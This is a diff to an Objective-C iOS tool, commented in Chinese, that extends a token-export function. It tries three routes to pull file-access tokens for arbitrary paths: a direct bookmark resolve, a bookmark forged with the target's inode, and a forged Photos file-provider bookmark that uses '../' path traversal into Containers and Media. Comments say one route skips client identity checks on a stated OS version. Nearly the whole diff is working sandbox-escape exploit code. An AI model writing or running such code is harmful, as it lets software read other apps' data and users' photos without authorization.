@@ -687,8 +687,27 @@ static NSData *BookmarkFor(NSString *path, NSString **outErr) {
 
 #pragma mark - token export / import
 
+/// 统一打包导出结果：令牌原样返回，全程不消费。
+static NSDictionary *ExportResult(NSString *path, NSString *route, NSString *resolved, NSData *scope) {
+    NSString *cls = TokenClass(scope);
+    NSString *tok = [[NSString alloc] initWithData:scope encoding:NSASCIIStringEncoding];
+    L(@"  [%@] token class=%@ (%lu B) — 不消费，原样导出", route, cls, (unsigned long)scope.length);
+    return @{ @"ok": @YES, @"stage": @"done", @"route": route,
+              @"resolvedPath": resolved ?: path,
+              @"token": tok ?: @"", @"tokenClass": cls,
+              @"tokenBytes": @(scope.length), @"tokenPreview": TokenPreview(scope) };
+}
+
+// 定义在文件后部，这里先声明给导出流程用。
+static BOOL FPCarrier(NSData **outBM, NSString **outBlob, NSString **outDomain);
+static NSString *FPIDMake(NSString *blob, NSString *provider, NSString *domain, NSString *item);
+static NSData *RebuildWithKey(NSData *src, uint32_t key, NSData *newRec,
+                              uint32_t newType, BOOL drop, NSString **err);
+
 NSDictionary *hd_export_token(NSString *path) {
-    // 令牌助手用：只解析拿令牌，不消费——消费这一步留给壁纸匣那边做。
+    // 令牌助手用：只解析拿令牌，全程不消费——消费这一步留给壁纸匣那边做。
+    // 三条路照通用档的顺序：直路 → fid 路（载体书签）→ photos 路（穿越书签）。
+    // 直路被拒不代表载体路也被拒：27.0.x 上载体路不查客户端身份，同机实证可通。
     ReconnectIfLost();
     if (!gProxy) {
         NSDictionary *c = hd_connect();
@@ -708,6 +727,14 @@ NSDictionary *hd_export_token(NSString *path) {
                   @"error": [NSString stringWithFormat:@"lstat failed, errno=%@", before[@"errnoValue"]] };
     }
 
+    // 签名核对只为日志与提示：本机已验证能通的配置里 Siri 权限都是关掉的，
+    // 重签工具默认会把证书全部权限塞进来，这里如实报出来供对照。
+    NSDictionary *signing = hd_signing_info();
+    L(@"  signing: %@", signing[@"summary"]);
+    BOOL siriPresent = [signing[@"siriEntitlement"] isEqualToString:@"present"];
+    if (siriPresent)
+        L(@"  注意：签名里带 Siri 权限（重签工具塞入）。已验证能通的配置是关掉它——三条路都失败时，在签名工具里关掉 Siri 权限重签再试。");
+
     NSString *bmErr = nil;
     NSData *bm = BookmarkFor(path, &bmErr);
     if (!bm.length) {
@@ -718,18 +745,100 @@ NSDictionary *hd_export_token(NSString *path) {
 
     __block NSString *resolved = nil, *xerr = nil;
     __block NSData *scope = nil;
+    NSMutableArray<NSString *> *fails = [NSMutableArray array];
+
+    // —— 直路：目标路径自己的书签 ——
     ResolveOnceTimeout(bm, &resolved, &scope, &xerr, 8);
-    if (!scope.length) {
-        L(@"  resolveBookmarkData -> %@", xerr ?: @"no reply within 8s");
-        return @{ @"ok": @NO, @"stage": @"timeout", @"error": xerr ?: @"no reply within 8s" };
+    if (scope.length) return ExportResult(path, @"direct", resolved, scope);
+    NSString *directErr = xerr ?: @"no reply within 8s";
+    L(@"  直路 resolveBookmarkData -> %@", directErr);
+    [fails addObject:[NSString stringWithFormat:@"直路 %@", directErr]];
+
+    // —— fid 路：载体书签 + 目标 inode（不消费，令牌原样导出）——
+    ReconnectIfLost();
+    NSData *carrier = nil; NSString *blob = nil, *dom = nil;
+    if (FPCarrier(&carrier, &blob, &dom)) {
+        struct stat st;
+        if (lstat(path.fileSystemRepresentation, &st) == 0) {
+            NSString *fpid = FPIDMake(blob, @"com.apple.FileProvider.LocalStorage", @"",
+                                      [NSString stringWithFormat:@"fid=%llu",
+                                       (unsigned long long)st.st_ino]);
+            NSString *er = nil;
+            NSData *forged = RebuildWithKey(carrier, 0x2070,
+                                            [fpid dataUsingEncoding:NSUTF8StringEncoding],
+                                            0x0101, NO, &er);
+            if (forged) {
+                L(@"  fid 路：载体 %lu B，fid=%llu", (unsigned long)carrier.length,
+                  (unsigned long long)st.st_ino);
+                resolved = nil; xerr = nil; scope = nil;
+                ResolveOnceTimeout(forged, &resolved, &scope, &xerr, 8);
+                if (scope.length) return ExportResult(path, @"fid", resolved, scope);
+                NSString *fidErr = xerr ?: @"no reply within 8s";
+                L(@"  fid 路 resolveBookmarkData -> %@", fidErr);
+                [fails addObject:[NSString stringWithFormat:@"fid 路 %@", fidErr]];
+            } else {
+                L(@"  fid 路：伪造书签失败 %@", er ?: @"?");
+                [fails addObject:[NSString stringWithFormat:@"fid 路 伪造书签失败 %@",
+                                  er ?: @"?"]];
+            }
+        } else {
+            L(@"  fid 路：拿不到目标 inode（errno=%d），跳过", errno);
+            [fails addObject:@"fid 路 拿不到目标 inode"];
+        }
+    } else {
+        L(@"  fid 路：没有载体书签，跳过");
+        [fails addObject:@"fid 路 没有载体书签"];
     }
 
-    NSString *cls = TokenClass(scope);
-    NSString *tok = [[NSString alloc] initWithData:scope encoding:NSASCIIStringEncoding];
-    L(@"  token class=%@ (%lu B) — 不消费，原样导出", cls, (unsigned long)scope.length);
-    return @{ @"ok": @YES, @"stage": @"done", @"resolvedPath": resolved ?: path,
-              @"token": tok ?: @"", @"tokenClass": cls, @"tokenBytes": @(scope.length),
-              @"tokenPreview": TokenPreview(scope) };
+    // —— photos 路：穿越书签（Containers/Media 相对路径）——
+    ReconnectIfLost();
+    if (FPCarrier(&carrier, &blob, &dom)) {
+        NSString *canonical = NormalizedPrivatePath([path stringByStandardizingPath]);
+        NSString *containersRoot = @"/private/var/mobile/Containers";
+        NSString *mediaRoot = @"/private/var/mobile/Media";
+        NSString *item = nil;
+        if ([canonical hasPrefix:[containersRoot stringByAppendingString:@"/"]]) {
+            item = [@"../../../../"
+                    stringByAppendingString:[canonical substringFromIndex:containersRoot.length + 1]];
+        } else if ([canonical isEqualToString:mediaRoot] ||
+                   [canonical hasPrefix:[mediaRoot stringByAppendingString:@"/"]]) {
+            item = @"../../../../../Media";
+            if (canonical.length > mediaRoot.length)
+                item = [item stringByAppendingString:[canonical substringFromIndex:mediaRoot.length]];
+        }
+        if (item) {
+            NSString *fpid = FPIDMake(blob, @"com.apple.mobileslideshow.PhotosFileProvider",
+                                      @"", item);
+            NSString *er = nil;
+            NSData *forged = RebuildWithKey(carrier, 0x2070,
+                                            [fpid dataUsingEncoding:NSUTF8StringEncoding],
+                                            0x0101, NO, &er);
+            if (forged) {
+                L(@"  photos 路：穿越书签 item=%@", item);
+                resolved = nil; xerr = nil; scope = nil;
+                ResolveOnceTimeout(forged, &resolved, &scope, &xerr, 8);
+                if (scope.length) return ExportResult(path, @"photos", resolved, scope);
+                NSString *phErr = xerr ?: @"no reply within 8s";
+                L(@"  photos 路 resolveBookmarkData -> %@", phErr);
+                [fails addObject:[NSString stringWithFormat:@"photos 路 %@", phErr]];
+            } else {
+                L(@"  photos 路：伪造书签失败 %@", er ?: @"?");
+                [fails addObject:[NSString stringWithFormat:@"photos 路 伪造书签失败 %@",
+                                  er ?: @"?"]];
+            }
+        } else {
+            L(@"  photos 路：路径不在 Containers/Media 之下，跳过");
+            [fails addObject:@"photos 路 路径不在覆盖范围"];
+        }
+    } else {
+        [fails addObject:@"photos 路 没有载体书签"];
+    }
+
+    NSMutableString *err = [NSString stringWithFormat:@"全部三条路都没拿到令牌：%@",
+                            [fails componentsJoinedByString:@"；"]];
+    if (siriPresent)
+        [err appendString:@"。签名里带 Siri 权限，先在签名工具里关掉它重签再试。"];
+    return @{ @"ok": @NO, @"stage": @"timeout", @"error": err };
 }
 
 NSDictionary *hd_import_token(NSString *path, NSString *token) {
